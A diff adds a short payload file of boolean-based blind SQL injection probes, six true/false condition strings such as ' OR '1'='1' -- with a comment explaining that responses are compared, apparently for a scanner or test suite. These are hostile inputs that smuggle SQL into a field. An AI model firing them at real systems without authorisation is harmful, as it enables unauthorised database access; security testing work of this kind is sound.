@@ -1,0 +1,7 @@
+# Boolean-based blind SQL injection probes — compare true vs false condition responses
+1 AND 1=1--
+1 AND 1=2--
+' AND '1'='1' --
+' AND '1'='2' --
+' OR '1'='1' --
+' OR '1'='2' --
